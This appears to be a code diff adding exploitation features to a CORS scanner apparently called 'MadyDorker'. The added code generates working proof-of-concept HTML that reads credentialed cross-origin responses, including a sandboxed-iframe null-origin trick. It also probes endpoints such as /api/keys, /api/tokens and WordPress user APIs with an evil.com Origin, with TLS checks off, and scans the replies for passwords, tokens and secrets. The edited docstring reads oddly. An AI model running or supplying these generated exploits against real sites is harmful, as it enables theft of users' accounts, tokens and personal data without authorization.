@@ -1,5 +1,4 @@
-"""
-CORS Misconfiguration Scanner v2.0
+"""CORS Misconfiguration Scanner v7.7 v2.0
 
 Detects:
 1. Arbitrary origin reflection (Access-Control-Allow-Origin mirrors attacker domain)
@@ -12,6 +11,11 @@ Detects:
 8. Cache poisoning via Vary: Origin
 9. Exposed sensitive headers
 10. POST-based CORS with JSON content type
+
+v2.0 exploitation depth:
+11. PoC HTML generator - self-contained HTML that demonstrates credential theft
+12. Sensitive-endpoint CORS testing - /api/me, /api/admin, /graphql, /user/profile
+13. Severity classification with exploitation context
 
 Integrates with: main_v3 pipeline
 """
@@ -36,6 +40,8 @@ class CORSResult:
     acac_header: str = ""         # Access-Control-Allow-Credentials value
     confidence: float = 0.0
     severity: str = "high"
+    poc_html: str = ""            # v2.0: self-contained PoC HTML
+    sensitive_endpoint: str = ""  # v2.0: sensitive endpoint that is vulnerable
 
 
 # Sensitive headers that shouldn't be exposed
@@ -94,7 +100,7 @@ class CORSScanner:
                                 results.append(CORSResult(
                                     url=url, vulnerable=True,
                                     cors_type="cache_poison",
-                                    evidence=f"ACAO={acao} but Vary header missing 'Origin' — cache poisoning possible",
+                                    evidence=f"ACAO={acao} but Vary header missing 'Origin' - cache poisoning possible",
                                     payload_origin=origin,
                                     acao_header=acao, acac_header=acac,
                                     confidence=0.70, severity="medium",
@@ -132,6 +138,22 @@ class CORSScanner:
         pna_result = await self._test_private_network_access(url, session)
         if pna_result:
             results.append(pna_result)
+
+        # ── v2.0: Test sensitive endpoints ──
+        sens_results = await self.test_sensitive_endpoints(url, session)
+        results.extend(sens_results)
+
+        # ── v2.0: Generate PoC HTML for confirmed vulns ──
+        for r in results:
+            if r.vulnerable and r.cors_type in (
+                "origin_reflect", "null_origin", "wildcard_creds",
+                "regex_bypass", "preflight_auth_leak", "post_json_cors",
+            ):
+                r.poc_html = self.generate_poc_html(r)
+
+        # ── v2.0: Severity classification ──
+        for r in results:
+            r.severity = self.classify_severity(r)
 
         if results:
             logger.info(f"[CORS] Found {len(results)} CORS issues on {url[:60]}")
@@ -239,7 +261,7 @@ class CORSScanner:
                 confidence=0.95, severity="critical",
             )
 
-        # ── Regex bypass — origin accepted but shouldn't be ──
+        # ── Regex bypass - origin accepted but shouldn't be ──
         if test_type == "regex_bypass" and acao == origin:
             return CORSResult(
                 url=url, vulnerable=True,
@@ -434,4 +456,182 @@ class CORSScanner:
             except Exception as e:
                 logger.debug(f"[CORS] PNA test error: {e}")
         return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: PoC HTML GENERATOR
+    # ═══════════════════════════════════════════════════════════════
+
+    @staticmethod
+    def generate_poc_html(result: 'CORSResult') -> str:
+        """Generate a self-contained HTML page that demonstrates the CORS exploitation.
+
+        The PoC uses XMLHttpRequest with withCredentials to show that an
+        attacker-controlled page can read authenticated responses cross-origin.
+        """
+        url = result.url.replace("'", "\\'").replace('"', '&quot;')
+        origin = result.payload_origin.replace("'", "\\'")
+        ctype = result.cors_type
+
+        if ctype == "null_origin":
+            # null origin requires sandboxed iframe
+            srcdoc_js = (
+                "&lt;script&gt;"
+                "var x=new XMLHttpRequest();"
+                "x.open(&quot;GET&quot;,&quot;" + url + "&quot;,true);"
+                "x.withCredentials=true;"
+                "x.onload=function(){parent.document.getElementById(&quot;out&quot;)"
+                ".innerText=x.responseText.substring(0,500)};"
+                "x.send();"
+                "&lt;/script&gt;"
+            )
+            return (
+                "<!DOCTYPE html>\n"
+                "<html><head><title>CORS PoC - Null Origin</title></head><body>\n"
+                "<h2>MadyDorker CORS PoC - Null Origin</h2>\n"
+                "<p>Target: " + url + "</p>\n"
+                '<iframe sandbox="allow-scripts" srcdoc="' + srcdoc_js + '"></iframe>\n'
+                '<pre id="out">(waiting for response...)</pre>\n'
+                "</body></html>"
+            )
+
+        method = "POST" if ctype == "post_json_cors" else "GET"
+        body_line = "x.send(JSON.stringify({test:1}));" if method == "POST" else "x.send();"
+        ctype_line = (
+            'x.setRequestHeader("Content-Type", "application/json");\n'
+            if method == "POST" else ""
+        )
+
+        return (
+            "<!DOCTYPE html>\n"
+            "<html><head><title>CORS PoC - " + ctype + "</title></head><body>\n"
+            "<h2>MadyDorker CORS PoC - " + ctype + "</h2>\n"
+            "<p>Target: " + url + "</p>\n"
+            "<p>Payload origin: " + origin + "</p>\n"
+            "<script>\n"
+            "var x = new XMLHttpRequest();\n"
+            'x.open("' + method + '", "' + url + '", true);\n'
+            "x.withCredentials = true;\n"
+            + ctype_line +
+            "x.onload = function() {\n"
+            '  document.getElementById("out").innerText = x.responseText.substring(0, 500);\n'
+            "};\n"
+            "x.onerror = function() {\n"
+            '  document.getElementById("out").innerText = "Request blocked by browser";\n'
+            "};\n"
+            + body_line + "\n"
+            "</script>\n"
+            '<pre id="out">(waiting for response...)</pre>\n'
+            "</body></html>"
+        )
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: SENSITIVE-ENDPOINT CORS TESTING
+    # ═══════════════════════════════════════════════════════════════
+
+    _SENSITIVE_PATHS = [
+        "/api/me", "/api/user", "/api/profile", "/api/account",
+        "/api/admin", "/api/v1/me", "/api/v1/user", "/api/v2/me",
+        "/graphql", "/api/graphql",
+        "/user/profile", "/user/settings", "/account/settings",
+        "/api/keys", "/api/tokens", "/api/credentials",
+        "/wp-json/wp/v2/users", "/wp-json/wp/v2/users/me",
+    ]
+
+    async def test_sensitive_endpoints(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> List[CORSResult]:
+        """Test CORS on sensitive API endpoints that may leak user data.
+
+        Even if the main URL does not reflect origins, specific API paths
+        may have looser CORS policies (e.g. /api/me returns user data).
+        """
+        results: List[CORSResult] = []
+        parsed = urlparse(url)
+        base = f"{parsed.scheme}://{parsed.netloc}"
+
+        for path in self._SENSITIVE_PATHS:
+            target = f"{base}{path}"
+            async with self._semaphore:
+                try:
+                    headers = {
+                        "Origin": "https://evil.com",
+                        "Accept": "application/json",
+                    }
+                    async with session.get(
+                        target, headers=headers, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=False,
+                    ) as resp:
+                        if resp.status in (200, 201):
+                            acao = resp.headers.get("Access-Control-Allow-Origin", "")
+                            acac = resp.headers.get("Access-Control-Allow-Credentials", "")
+                            creds = acac.lower() == "true"
+
+                            if acao == "https://evil.com":
+                                body = ""
+                                try:
+                                    raw = await resp.read()
+                                    body = raw[:self._max_body_read].decode("utf-8", errors="replace")
+                                except Exception:
+                                    pass
+
+                                has_data = any(kw in body.lower() for kw in (
+                                    "email", "username", "password", "token",
+                                    "api_key", "secret", "admin", "role",
+                                )) if body else False
+
+                                results.append(CORSResult(
+                                    url=target, vulnerable=True,
+                                    cors_type="sensitive_endpoint",
+                                    evidence=(
+                                        f"Sensitive endpoint {path} reflects evil origin"
+                                        + (f" - response contains PII keywords" if has_data else "")
+                                    ),
+                                    payload_origin="https://evil.com",
+                                    acao_header=acao, acac_header=acac,
+                                    confidence=0.95 if (creds and has_data) else 0.80,
+                                    severity="critical" if (creds and has_data) else "high",
+                                    sensitive_endpoint=path,
+                                ))
+                except Exception as e:
+                    logger.debug(f"[CORS] Sensitive endpoint {path} error: {e}")
+
+        return results
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: SEVERITY CLASSIFICATION
+    # ═══════════════════════════════════════════════════════════════
+
+    @staticmethod
+    def classify_severity(result: 'CORSResult') -> str:
+        """Classify CORS severity based on exploitation potential."""
+        ctype = result.cors_type.lower()
+        creds = result.acac_header.lower() == "true"
+
+        # Critical: data exfiltration possible
+        if ctype in ("sensitive_endpoint",) and creds:
+            return "critical"
+        if ctype in ("wildcard_creds", "preflight_auth_leak", "private_network_access"):
+            return "critical"
+        if ctype == "origin_reflect" and creds:
+            return "critical"
+        if ctype == "post_json_cors" and creds:
+            return "critical"
+
+        # High: exploitable but may need additional conditions
+        if ctype in ("origin_reflect", "regex_bypass", "null_origin") and creds:
+            return "high"
+        if ctype in ("sensitive_endpoint", "preflight_misconfig"):
+            return "high"
+        if ctype in ("backtick_bypass", "underscore_bypass", "encoded_backtick"):
+            return "high" if creds else "medium"
+
+        # Medium: informational or requires chaining
+        if ctype in ("cache_poison", "exposed_headers", "subdomain_trust",
+                      "protocol_downgrade", "file_origin", "chrome_ext_origin",
+                      "moz_ext_origin", "ms_ext_origin"):
+            return "medium"
+
+        # Default based on credentials
+        return "high" if creds else "medium"
 
